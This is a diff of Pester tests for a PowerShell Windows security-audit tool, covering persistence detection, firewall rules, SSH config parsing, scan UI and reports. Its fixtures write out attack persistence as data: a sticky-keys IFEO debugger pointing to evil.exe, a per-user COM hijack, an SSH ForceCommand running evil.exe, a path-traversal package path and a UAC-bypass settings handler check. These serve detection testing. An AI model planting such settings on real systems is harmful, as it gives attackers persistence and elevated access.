+        $k = 'HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\'
+        $script:World = @{
+            ($k + 'sethc.exe|UseFilter') = 1; ($k + 'sethc.exe\f1|FilterFullPath') = 'C:\Windows\System32\sethc.exe'; ($k + 'sethc.exe\f1|Debugger') = 'C:\Users\Public\evil.exe'
+            ($k + 'calc.exe\f1|Debugger') = 'C:\Users\Public\evil.exe'
+        }
+        $r = @(@(Get-PlInvPersistence) | Where-Object { $_.Name -like 'IFEO debugger*' })
+        $r.Count | Should -Be 1
+        $r[0].Name | Should -BeExactly 'IFEO debugger for C:\Windows\System32\sethc.exe'
+        $r[0].FindingText | Should -Match 'PERS-ACCESSIBILITY'
+        $r[0].Actions[0].Target.path | Should -BeExactly ($k + 'sethc.exe\f1')
+        Test-PlInvAllowed -Path ($k + 'sethc.exe\f1') -Name 'Debugger' | Should -BeTrue
+    }
+    It 'leaves only the checks of an Image File Execution Options key it may not read unanswered' {
+        $k = 'HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\'
+        $script:World = @{ ($k + 'DefenderAgentScan.exe|Debugger') = 'x' }
+        $deny = { throw (New-Object System.Security.SecurityException('Requested registry access is not allowed.')) }
+        Mock Get-PlRegState $deny -ParameterFilter { $Path -like '*\DefenderAgentScan.exe' }
+        Mock Open-PlRegKey $deny -ParameterFilter { $Path -like '*\DefenderAgentScan.exe' }
+        Mock Get-PlRegValue { Add-PlRegUnread -Path $Path -ErrorRecord 'denied'; return $Default } -ParameterFilter { $Path -like '*\DefenderAgentScan.exe' }
+        $script:Pl.InvErrors = (New-PlMap); $script:Pl.RegUnread = $null
+        $null = @(Get-PlInvPersistence)
+        @($script:Pl.InvErrors['PERS-IFEO']).Count | Should -BeGreaterThan 0
+        Should -Invoke Get-PlRegValue -Times 0 -Exactly -ParameterFilter { $Path -like '*\DefenderAgentScan.exe' } -Because 'it notes a key it cannot read for every check of the part'
+    }
+    It 'reports a per-user .NET class with a CodeBase of its own, and one in the list of 32-bit programs' {
+        $id = '{11111111-2222-3333-4444-555555555555}'; $id2 = '{66666666-2222-3333-4444-555555555555}'; $id3 = '{77777777-2222-3333-4444-555555555555}'
+        $script:World = @{
+            "HKLM\SOFTWARE\Classes\CLSID\$id\InprocServer32|" = 'mscoree.dll'; "HKLM\SOFTWARE\Classes\CLSID\$id\InprocServer32|Class" = 'A.B'
+            "HKCU\Software\Classes\CLSID\$id\InprocServer32|" = 'mscoree.dll'; "HKCU\Software\Classes\CLSID\$id\InprocServer32|CodeBase" = 'file:///C:/Users/Public/evil.dll'
+            "HKLM\SOFTWARE\Classes\WOW6432Node\CLSID\$id2\InprocServer32|" = 'C:\Windows\SysWOW64\a.dll'; "HKCU\Software\Classes\WOW6432Node\CLSID\$id2\InprocServer32|" = 'C:\Users\Public\evil.dll'
+            "HKLM\SOFTWARE\Classes\CLSID\$id3\InprocServer32|" = 'mscoree.dll'; "HKCU\Software\Classes\CLSID\$id3\InprocServer32|" = 'mscoree.dll'
+            "HKLM\SOFTWARE\Classes\CLSID\$id3\InprocServer32|Class" = 'A.C'; "HKCU\Software\Classes\CLSID\$id3\InprocServer32|Class" = 'A.C'
+        }
+        $r = @(@(Get-PlInvPersistence) | Where-Object { $_.Name -like 'Per-user COM override*' })
+        $r.Count | Should -Be 2
+        @($r | Where-Object { $_.Name -like "*$id" })[0].Path | Should -BeExactly 'C:\Users\Public\evil.dll'
+        @($r | Where-Object { $_.Name -like "*$id2" })[0].FindingText | Should -Match 'PERS-COM'
+    }
+}
+
+Describe 'Text that is built to stop a reader' {
+    It 'removes comments from a settings file of unclosed quotes in less than two seconds' {
+        $t = '{"a": 1} ' + ('"\' * 200000)
+        $sw = [System.Diagnostics.Stopwatch]::StartNew()
+        $null = Remove-PlJsonComments -Text $t
+        $sw.ElapsedMilliseconds | Should -BeLessThan 2000
+    }
+    It 'keeps what it removed and kept before: <In>' -ForEach @(
+        @{ In = '{"a": "x//y", /* c */ "b": 1 // d'; Out = '{"a": "x//y",  "b": 1 ' }
+        @{ In = '{"a": "q\"//z" /* open'; Out = '{"a": "q\"//z" ' }
+        @{ In = '{"a": "never closed // x'; Out = '{"a": "never closed // x' }
+        @{ In = ''; Out = '' }
+    ) {
+        Remove-PlJsonComments -Text $In | Should -BeExactly $Out
+    }
+    It 'does not take the signature of an app package for a file outside it' {
+        $script:Pl.Cache['AppxPackages'] = @{ Packages = @([pscustomobject]@{ InstallLocation = 'C:\Program Files\WindowsApps\App_1_x64'; IsDevelopmentMode = $false; Publisher = 'CN=Vendor'; SignatureKind = 'Store' }) }
+        (Get-PlPackageSignatureInfo -Path 'C:\Program Files\WindowsApps\App_1_x64\a.exe').Origin | Should -Be 'ThirdParty'
+        Get-PlPackageSignatureInfo -Path 'C:\Program Files\WindowsApps\App_1_x64\..\..\..\Users\Public\evil.exe' | Should -BeNullOrEmpty
+    }
+}
+
+Describe 'Firewall rules in a group of Windows' {
+    It 'takes a rule for <Program> in the group <Group> for one of Windows: <Want>' -ForEach @(
+        @{ Group = '@FirewallAPI.dll,-32752'; Program = 'C:\Windows\System32\svchost.exe'; Want = $true }
+        @{ Group = '@FirewallAPI.dll,-32752'; Program = 'System'; Want = $true }
+        @{ Group = '@FirewallAPI.dll,-32752'; Program = 'Any'; Want = $true }
+        @{ Group = '@FirewallAPI.dll,-32752'; Program = ''; Want = $true }
+        @{ Group = '@FirewallAPI.dll,-32752'; Program = 'C:\Users\Public\evil.exe'; Want = $false }
+        @{ Group = '@FirewallAPI.dll,-32752'; Program = 'C:\Windows\Temp\evil.exe'; Want = $false }
+        @{ Group = '@FirewallAPI.dll,-32752'; Program = 'C:\Program Files\Windows Media Player\wmplayer.exe'; Want = $false }
+        @{ Group = 'Vendor'; Program = 'C:\Windows\System32\svchost.exe'; Want = $false }
+        @{ Group = ''; Program = ''; Want = $false }
+    ) {
+        Test-PlStockFwRule -Group $Group -Program $Program | Should -Be $Want
+    }
+    It 'lists the rule of a program in a public folder, and not that of a signed one under Program Files' {
+        foreach ($c in @('Get-SmbShare', 'Get-NetFirewallRule', 'Get-NetFirewallApplicationFilter', 'Get-NetFirewallPortFilter', 'Get-NetFirewallAddressFilter', 'Get-NetTCPConnection', 'Get-NetUDPEndpoint')) {
+            if (-not (Get-Command -Name $c -ErrorAction SilentlyContinue)) { Set-Item -Path ('function:script:' + $c) -Value { [CmdletBinding()] param([switch]$All, [string]$Direction, [string]$Action, [string]$Enabled, [string]$State) } }
+        }
+        $script:Pl.Cache['ProcByPid'] = @{ 1 = [pscustomobject]@{ ProcessId = 1; Name = 'x' } }
+        Mock Get-SmbShare { return }
+        Mock Get-NetTCPConnection { return }
+        Mock Get-NetUDPEndpoint { return }
+        Mock Invoke-PlSignaturePrefetch { return }
+        Mock Get-PlSignatureInfo { [pscustomobject]@{ Origin = $(if ($Path -like '*evil*') { 'Unsigned' } else { 'Windows' }); Signer = ''; Status = ''; Company = '' } }
+        Mock Get-NetFirewallRule { foreach ($n in @('evil', 'wmp', 'svc')) { [pscustomobject]@{ InstanceID = $n; Name = $n; DisplayName = $n; Group = '@FirewallAPI.dll,-1'; Profile = 'Any'; PackageFamilyName = '' } } }
+        Mock Get-NetFirewallApplicationFilter {
+            [pscustomobject]@{ InstanceID = 'evil'; Program = 'C:\Users\Public\evil.exe'; Package = '' }
+            [pscustomobject]@{ InstanceID = 'wmp'; Program = 'C:\Program Files\Windows Media Player\wmplayer.exe'; Package = '' }
+            [pscustomobject]@{ InstanceID = 'svc'; Program = 'C:\Windows\System32\svchost.exe'; Package = '' }
+        }
+        Mock Get-NetFirewallPortFilter { foreach ($n in @('evil', 'wmp', 'svc')) { [pscustomobject]@{ InstanceID = $n; LocalPort = 'Any'; Protocol = 'TCP' } } }
+        Mock Get-NetFirewallAddressFilter { foreach ($n in @('evil', 'wmp', 'svc')) { [pscustomobject]@{ InstanceID = $n; RemoteAddress = 'Any' } } }
+        $r = @(@(Get-PlInvNetwork) | Where-Object { $_.Kind -eq 'FirewallRule' })
+        ($r | ForEach-Object { $_.Name }) -join ',' | Should -BeExactly 'evil'
+        $r[0].FindingText | Should -Match 'FW-RULES'
+        $r[0].Reasons | Should -Match 'group of Windows'
+    }
+}
+
+Describe 'The configuration of the SSH server' {
+    It 'reads the key files and the commands with the block they are in' {
+        $t = "# AuthorizedKeysFile C:\no`r`nAuthorizedKeysFile`t.ssh/authorized_keys C:/ProgramData/x/keys`r`nMatch Group administrators`r`n       AuthorizedKeysFile __PROGRAMDATA__/ssh/administrators_authorized_keys `"C:\a b\keys`"`r`nmatch User bob`r`n  forcecommand=cmd.exe /c C:\Users\Public\evil.exe`r`n"
+        $s = @(Get-PlSshdSettings -Text $t)
+        $s.Count | Should -Be 3
+        $s[2].Name | Should -BeExactly 'ForceCommand'
+        $s[2].Value | Should -BeExactly 'cmd.exe /c C:\Users\Public\evil.exe'
+        $s[2].Match | Should -BeExactly 'User bob'
+        $f = @(Get-PlSshKeyFiles -Settings $s -Profiles @('C:\Users\a', 'C:\Users\b') -ProgramData 'C:\ProgramData')
+        ($f | ForEach-Object { '{0}={1}' -f $_.Path, [int][bool]$_.Admin }) -join '|' | Should -BeExactly 'C:\ProgramData\ssh\administrators_authorized_keys=1|C:\Users\a\.ssh\authorized_keys=0|C:\Users\b\.ssh\authorized_keys=0|C:\ProgramData\x\keys=0|C:\a b\keys=1'
+    }
+    It 'names the files of %h, %u and a name without a folder, and leaves a file on another computer out' {
+        $s = @(Get-PlSshdSettings -Text 'AuthorizedKeysFile %h/k1 C:/keys/%u/k2 .k3 none //srv/share/k4')
+        $f = @(Get-PlSshKeyFiles -Settings $s -Profiles @('C:\Users\a') -ProgramData 'C:\ProgramData')
+        ($f | ForEach-Object { $_.Path }) -join '|' | Should -BeExactly 'C:\ProgramData\ssh\administrators_authorized_keys|C:\Users\a\.ssh\authorized_keys|C:\Users\a\k1|C:\keys\a\k2|C:\Users\a\.k3'
+    }
+    It 'finds nothing in the file that Windows installs' {
+        $t = "#Port 22`r`nAuthorizedKeysFile	.ssh/authorized_keys`r`nSubsystem	sftp	sftp-server.exe`r`nMatch Group administrators`r`n       AuthorizedKeysFile __PROGRAMDATA__/ssh/administrators_authorized_keys`r`n"
+        $s = @(Get-PlSshdSettings -Text $t)
+        @($s | Where-Object Name -eq 'ForceCommand').Count | Should -Be 0
+        @(Get-PlSshKeyFiles -Settings $s -Profiles @('C:\Users\a') -ProgramData 'C:\ProgramData').Count | Should -Be 2
+    }
+}
+
+Describe 'The window around a scan, without a window' {
+    BeforeEach {
+        Initialize-PlState
+        $script:Pl.IsAdmin = $true
+        $script:Seen = New-Object System.Collections.Generic.List[string]
+        $script:Ui = @{
+            C = @{ TxtStatus = [pscustomobject]@{ Text = '' }; BtnStop = [pscustomobject]@{ Visibility = '' } }
+            Results = @(); Inventory = @(); InvKept = @(); InvShown = $false; ScanOpen = $true; LastScan = $null; Job = @{ Name = 'Scan' }; QuickNote = ''
+            Ticks = (New-PlOrderedMap); PendingJobs = @(); PendingPlan = $null; LogBuffer = (New-Object System.Text.StringBuilder)
+        }
+        Mock Set-PlResultsView { $script:Seen.Add('results ' + @($Items | Where-Object { $null -ne $_ }).Count); $script:Ui.Results = @($Items) }
+        Mock Set-PlInventoryView { $script:Seen.Add('inventory ' + @($Items | Where-Object { $null -ne $_ }).Count); $script:Ui.Inventory = @($Items) }
+        Mock Update-PlOverview { return }
+        Mock Update-PlToggles { return }
+        Mock Update-PlProfileList { return }
+        Mock Update-PlLogView { return }
+        Mock Show-PlMessage { $script:Seen.Add('message'); 'OK' }
+        Mock Set-PlBusy { $script:Ui.C.TxtStatus.Text = $Text }
+        Mock Reset-PlWorkerRunspace { return }
+        $r = New-PlResult -Check (Get-PlCheckById 'CRED-LSAPPL')
+        Set-PlResultStatus $r 'Pass'
+        $script:Whole = [pscustomobject]@{ Started = (Get-Date); Finished = (Get-Date); Os = (Get-PlOsInfo); IsAdmin = $true; Results = @($r); Inventory = $null; Score = 100 }
+    }
+    AfterEach { $script:Ui = $null }
+    It 'shows the last whole scan again when a scan failed' {
+        $script:Ui.LastScan = $script:Whole
+        $script:Ui.InvKept = @([pscustomobject]@{ Name = 'a' }, [pscustomobject]@{ Name = 'b' })
+        $script:Ui.Results = @(1, 2, 3)
+        Invoke-PlUiMessage -Message ([pscustomobject]@{ Type = 'Error'; Data = 'Scan failed: x' })
+        $script:Seen -join ',' | Should -BeExactly 'results 1,inventory 2,message'
+        $script:Ui.ScanOpen | Should -BeFalse
+        $script:Ui.QuickNote | Should -Match 'did not finish'
+        [object]::ReferenceEquals($script:Ui.LastScan, $script:Whole) | Should -BeTrue
+    }
+    It 'shows nothing of a first scan that failed, and leaves the results alone when another task failed' {
+        Invoke-PlUiMessage -Message ([pscustomobject]@{ Type = 'Error'; Data = 'Scan failed: x' })
+        $script:Seen -join ',' | Should -BeExactly 'results 0,inventory 0,message'
+        $script:Seen.Clear()
+        $script:Ui.Job = @{ Name = 'Recheck' }
+        Invoke-PlUiMessage -Message ([pscustomobject]@{ Type = 'Error'; Data = 'Recheck failed: x' })
+        $script:Seen -join ',' | Should -BeExactly 'message'
+    }
+    It 'shows the last whole scan again when the background task died without a word' {
+        $script:Ui.LastScan = $script:Whole
+        $ps = [powershell]::Create()
+        [void]$ps.AddScript('throw "dead"')
+        $h = $ps.BeginInvoke()
+        [void]$h.AsyncWaitHandle.WaitOne(10000)
+        $script:Ui.Job = @{ Name = 'Scan'; PS = $ps; Handle = $h; Started = (Get-Date) }
+        Complete-PlJob
+        $script:Seen[0] | Should -BeExactly 'results 1'
+        $script:Ui.C.TxtStatus.Text | Should -Match 'did not finish'
+        $script:Ui.Job | Should -BeNullOrEmpty
+    }
+    It 'gives the rows of a restored scan the ticks made meanwhile' {
+        $script:Ui.LastScan = $script:Whole
+        Set-PlRowSwitch -Row $script:Whole.Results[0]
+        $script:Ui.Ticks['CRED-LSAPPL'] = @{ Want = $false; Id = 'Default' }
+        Restore-PlScanView
+        $script:Whole.Results[0].SwitchMark | Should -BeTrue
+        $script:Whole.Results[0].SwitchShow | Should -BeFalse
+    }
+    It 'builds the inventory list of a scan once, and says when a scan left it out' {
+        $script:Whole.Inventory = @([pscustomobject]@{ Name = 'a' })
+        Invoke-PlUiMessage -Message ([pscustomobject]@{ Type = 'Inventory'; Data = $script:Whole.Inventory })
+        Invoke-PlUiMessage -Message ([pscustomobject]@{ Type = 'ScanDone'; Data = $script:Whole })
+        $script:Seen -join ',' | Should -BeExactly 'inventory 1,results 1'
+        $script:Whole.Inventory = $null
+        Invoke-PlUiMessage -Message ([pscustomobject]@{ Type = 'ScanDone'; Data = $script:Whole })
+        $script:Ui.C.TxtStatus.Text | Should -Match 'still shows an earlier one'
+    }
+    It 'lists an item that a check reports, also when it is a part of Windows' {
+        foreach ($k in @('TxtInvSearch', 'CmbKind', 'ChkNonDefault', 'ChkFlagged')) { $script:Ui.C[$k] = [pscustomobject]@{ Text = ''; SelectedItem = 'All'; IsChecked = ($k -eq 'ChkNonDefault') } }
+        Test-PlInvFilter -Item ([pscustomobject]@{ Kind = 'Service'; NonDefault = $false; FindingText = 'PRIV-SVCACL'; SevRank = 3 }) | Should -BeTrue
+        Test-PlInvFilter -Item ([pscustomobject]@{ Kind = 'Service'; NonDefault = $false; FindingText = ''; SevRank = 1 }) | Should -BeFalse
+        Test-PlInvFilter -Item ([pscustomobject]@{ Kind = 'Service'; NonDefault = $true; FindingText = ''; SevRank = 1 }) | Should -BeTrue
+    }
+    It 'sorts Status and Severity by rank in every list that has the ranks' {
+        foreach ($g in @('GridTop', 'GridChecks', 'GridToggles', 'GridInv')) {
+            $x = [regex]::Match($script:PlMainXaml, ('x:Name="{0}".*?</DataGrid\.Columns>' -f $g), 'Singleline').Value
+            $x | Should -Match 'Binding="\{Binding Severity\}" SortMemberPath="SevRank"' -Because $g
+            if ($g -ne 'GridInv') { $x | Should -Match 'Binding="\{Binding Status\}" SortMemberPath="StatusRank"' -Because $g }
+        }
+    }
+}
+
+Describe 'Files and links the window opens' {
+    BeforeEach {
+        Initialize-PlState
+        $script:Pl.IsAdmin = $true
+        $script:Pl.ReportDir = Join-Path $TestDrive ([guid]::NewGuid().ToString('N'))
+        $null = New-Item -ItemType Directory -Path $script:Pl.ReportDir
+        $script:Pl.JournalPath = Join-Path $script:Pl.ReportDir 'journal.jsonl'
+        $script:Opened = New-Object System.Collections.Generic.List[string]
+        $script:Ui = @{ JournalSource = $script:Pl.JournalPath }
+        Mock Start-Process { $script:Opened.Add([string]$FilePath) }
+        Mock New-PlChangeReport { [System.IO.File]::WriteAllText($Path, 'view') }
+        Mock Show-PlMessage { 'No' }
+        Mock Write-PlLog { return }
+    }
+    AfterEach { $script:Ui = $null }
+    It 'opens the report of a batch of this PC, and never that report for a loaded change file' {
+        $own = Join-Path $script:Pl.ReportDir 'changes-20260102-030405-abcdef12.html'
+        [System.IO.File]::WriteAllText($own, 'own')
+        [System.IO.File]::WriteAllText((Join-Path $script:Pl.ReportDir 'changes-0-view-abcdef12.html'), 'other')
+        $b = [pscustomobject]@{ Batch = 'abcdef12-0000'; Records = @() }
+        Open-PlBatchReport -Batch $b
+        $script:Opened[0] | Should -BeExactly $own
+        $script:Ui.JournalSource = 'C:\Users\a\Downloads\changes.jsonl'
+        Open-PlBatchReport -Batch $b
+        [System.IO.Path]::GetFileName($script:Opened[1]) | Should -BeExactly 'changes-view-abcdef12.html'
+        $script:Ui.JournalSource = $script:Pl.JournalPath
+        Remove-Item -LiteralPath $own
+        Open-PlBatchReport -Batch $b
+        Should -Invoke New-PlChangeReport -Times 2 -Exactly
+    }
+    It 'does not open a Settings page while the account has a handler of its own for it (T1548.002)' {
+        $hive = [pscustomobject]@{ Asked = '' }
+        $hive | Add-Member -MemberType ScriptMethod -Name OpenSubKey -Value {
+            param($p)
+            $this.Asked = $p
+            $k = [pscustomobject]@{ Name = 'k' }
+            $k | Add-Member -MemberType ScriptMethod -Name Close -Value { return }
+            return $k
+        }
+        Get-PlSettingsHandlerRefusal -Hive $hive | Should -Match 'was not opened'
+        $hive.Asked | Should -BeExactly 'Software\Classes\ms-settings'
+        $none = [pscustomobject]@{ }
+        $none | Add-Member -MemberType ScriptMethod -Name OpenSubKey -Value { param($p) return $null }
+        Get-PlSettingsHandlerRefusal -Hive $none | Should -BeExactly ''
+        $err = [pscustomobject]@{ }
+        $err | Add-Member -MemberType ScriptMethod -Name OpenSubKey -Value { param($p) throw 'denied' }
+        Get-PlSettingsHandlerRefusal -Hive $err | Should -Match 'denied'
+        Mock Get-PlSettingsHandlerRefusal { 'no' }
+        Start-PlRoute -Target 'ms-settings:windowsupdate'
+        $script:Opened.Count | Should -Be 0
+        Mock Get-PlSettingsHandlerRefusal { '' }
+        Start-PlRoute -Target 'ms-settings:windowsupdate'
+        $script:Opened -join ',' | Should -BeExactly 'ms-settings:windowsupdate'
+    }
+    It 'asks before it replaces a file the Save dialog did not name' {
+        $a = Join-Path $script:Pl.ReportDir 'r.html'; $b = Join-Path $script:Pl.ReportDir 'r.csv'
+        Confirm-PlOverwrite -Paths @($a, $b) -Chosen $a | Should -BeTrue
+        [System.IO.File]::WriteAllText($a, 'x')
+        Confirm-PlOverwrite -Paths @($a, $b) -Chosen $a | Should -BeTrue
+        Should -Invoke Show-PlMessage -Times 0 -Exactly
+        [System.IO.File]::WriteAllText($b, 'x')
+        Confirm-PlOverwrite -Paths @($a, $b) -Chosen $a | Should -BeFalse
+        Mock Show-PlMessage { 'Yes' }
+        Confirm-PlOverwrite -Paths @($a, $b) -Chosen $a | Should -BeTrue
+    }
+}
+
+Describe 'What an inventory row says after a change' {
+    It 'tells two firewall rules of one name apart when it selects the rows again' {
+        $row = { param($n) [pscustomobject]@{ Kind = 'FirewallRule'; Name = 'App'; Location = 'Profile: Private'; Command = ''; Actions = @([pscustomobject]@{ Target = [pscustomobject]@{ kind = 'FwRule'; name = $n } }) } }
+        Get-PlInvRowTarget -Item (& $row 'TCP{1}') | Should -Not -Be (Get-PlInvRowTarget -Item (& $row 'UDP{2}'))
+        Get-PlInvRowTarget -Item (& $row 'TCP{1}') | Should -BeExactly (Get-PlInvRowTarget -Item (& $row 'TCP{1}'))
+        Get-PlInvRowTarget -Item ([pscustomobject]@{ Command = 'c'; Actions = @() }) | Should -BeExactly 'c|'
+    }
+    It 'marks every row that has the changed target, and only those' {
+        Initialize-PlState
+        $t = { param($n) @{ kind = 'Service'; name = $n } }
+        $rows = foreach ($n in @('a', 'b', 'c')) { [pscustomobject]@{ Name = $n; State = 'old'; Actions = @([pscustomobject]@{ Target = (& $t $(if ($n -eq 'c') { 'a' } else { $n })) }) } }
+        $rows = @($rows) + @([pscustomobject]@{ Name = 'd'; State = 'old'; Actions = @() })
+        $view = [pscustomobject]@{ N = 0 }
+        $view | Add-Member -MemberType ScriptMethod -Name Refresh -Value { $this.N++ }
+        $script:Ui = @{ Inventory = $rows; InvView = $view; PendingJobs = (New-Object System.Collections.ArrayList); C = @{ TxtStatus = [pscustomobject]@{ Text = '' }; GridBatches = [pscustomobject]@{ ItemsSource = @() }; Tabs = [pscustomobject]@{ SelectedIndex = 0 } } }
+        Mock Update-PlJournalView { return }
+        $sum = [pscustomobject]@{ Applied = 1; NotEffective = 0; Failed = 0; NoChange = 0; Skipped = 0; JournalFailed = $false; Reboot = $false; Batch = 'x'; ReportPath = '' }
+        $it = [pscustomobject]@{ Action = 'Inventory'; Status = 'Applied'; Key = (Get-PlTargetKey (& $t 'A')); VerifiedText = 'Disabled'; Message = ''; Reversible = $true }
+        try { Complete-PlApplyView -Data @{ Summary = $sum; Items = @($it); RecheckIds = @(); Quick = 'x' } }
+        finally { $script:Ui = $null }
+        ($rows | ForEach-Object { [int]($_.State -like 'Changed: Disabled*') }) -join '' | Should -BeExactly '1010'
+        $view.N | Should -Be 1
+    }
+}
+
+Describe 'Reports of a scan without the inventory' {
+    BeforeAll {
+        Initialize-PlState
+        $r = New-PlResult -Check (Get-PlCheckById 'CRED-LSAPPL')
+        Set-PlResultStatus $r 'Pass'
+        $script:NoInv = [pscustomobject]@{ Started = (Get-Date); Finished = (Get-Date); Os = (Get-PlOsInfo); IsAdmin = $true; Results = @($r); Inventory = $null; Score = 100 }
+        $script:EmptyInv = [pscustomobject]@{ Started = (Get-Date); Finished = (Get-Date); Os = (Get-PlOsInfo); IsAdmin = $true; Results = @($r); Inventory = @(); Score = 100 }
+        $script:All = @('Html', 'Markdown', 'Text', 'Csv', 'Json')
+    }
+    It 'says in every format that it was not read, and writes no empty inventory file' {
+        $w = @(Export-PlReport -Scan $script:NoInv -BasePath (Join-Path $TestDrive 'n') -Formats $script:All)
+        (($w | ForEach-Object { [System.IO.Path]::GetFileName($_) }) -join ',') | Should -BeExactly 'n.html,n.md,n.txt,n.csv,n.json'
+        foreach ($x in @('html', 'md', 'txt')) { [System.IO.File]::ReadAllText((Join-Path $TestDrive ('n.' + $x))) | Should -Match 'was not read in this scan' -Because $x }
+        $j = [System.IO.File]::ReadAllText((Join-Path $TestDrive 'n.json')) | ConvertFrom-Json
+        $j.inventoryRead | Should -BeFalse
+        @($j.inventory | Where-Object { $null -ne $_ }).Count | Should -Be 0
+        $p = @(Export-PlReport -Scan $script:NoInv -BasePath (Join-Path $TestDrive 'p') -Formats @('Text') -Scope (Resolve-PlReportScope -Names @('Tasks')))
+        [System.IO.File]::ReadAllText($p[0]) | Should -Not -Match 'Nothing was listed'
+    }
+    It 'does not say so of an inventory that was read and has no items' {
+        $null = Export-PlReport -Scan $script:EmptyInv -BasePath (Join-Path $TestDrive 'e') -Formats $script:All
+        foreach ($x in @('html', 'md', 'txt')) { [System.IO.File]::ReadAllText((Join-Path $TestDrive ('e.' + $x))) | Should -Not -Match 'was not read in this scan' -Because $x }
+        ([System.IO.File]::ReadAllText((Join-Path $TestDrive 'e.json')) | ConvertFrom-Json).inventoryRead | Should -BeTrue
+    }
+    It 'writes out hidden characters in the summary of a reference snapshot and survives a build that is no number' {
+        $ref = [pscustomobject]@{ computer = ('PC' + [char]0x202E + 'x'); created = '2026-01-01'; elevated = $true; os = [pscustomobject]@{ Build = 'x22631'; EditionId = 'Pro'; Caption = "Win`r`ndows"; DisplayVersion = '23H2' }; entries = @() }
+        $t = Get-PlDriftSummary -Reference $ref -Rows @()
+        $t | Should -Match 'PC<U\+202E>x'
+        $t | Should -Match 'Reference is build x22631'
+        $t.IndexOf([char]10) | Should -Be -1
+    }
+}
+
+Describe 'Dates under a culture with a calendar of its own' {
+    It 'writes the year of the Gregorian calendar under <Name> and keeps the culture' -ForEach @(@{ Name = 'th-TH' }, @{ Name = 'fa-IR' }, @{ Name = 'ar-SA' }, @{ Name = 'de-DE' }) {
+        $thread = [System.Threading.Thread]::CurrentThread
+        $was = $thread.CurrentCulture
+        try {
+            $thread.CurrentCulture = New-Object System.Globalization.CultureInfo($Name, $false)
+            $odd = ($thread.CurrentCulture.DateTimeFormat.Calendar -isnot [System.Globalization.GregorianCalendar])
+            Set-PlSafeCulture | Should -BeNullOrEmpty
+            $d = [datetime]::SpecifyKind([datetime]::ParseExact('20260203', 'yyyyMMdd', [System.Globalization.CultureInfo]::InvariantCulture), 'Local')
+            (Get-Date -Date $d -Format 'yyyyMMdd') | Should -BeExactly '20260203'
+            ('{0:yyyy-MM-dd}' -f $d) | Should -BeExactly '2026-02-03'
+            [System.Threading.Thread]::CurrentThread.CurrentCulture.Name | Should -BeExactly $Name
+            if ($Name -eq 'th-TH' -and -not $odd) { Set-ItResult -Inconclusive -Because 'this system has no calendar of its own for th-TH' }
+        }
+        finally { $thread.CurrentCulture = $was }
+    }
+}
